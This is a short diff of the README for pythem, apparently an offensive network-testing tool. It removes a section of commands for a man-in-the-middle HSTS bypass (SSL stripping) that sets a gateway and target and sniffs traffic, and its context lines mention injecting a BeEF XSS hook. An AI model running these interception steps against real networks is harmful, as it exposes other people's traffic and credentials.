@@ -50,18 +50,6 @@
   pythem> sniff core
 ```
 
-## Man-in-the-middle HSTS bypass - Strip SSL
-
-```
-  pythem> set interface wlan0
-  pythem> set gateway 192.168.0.1
-  pythem> set target 192.168.0.8
-  pythem> hstsbypass
-  [*] SSLKill initialized
-        |_by: m4n3dw0lf
-  pythem> sniff core
-```
-
 ## Man-in-the-middle inject BeEF hook
   
   - Start BeEF xss framework and get the hook script url
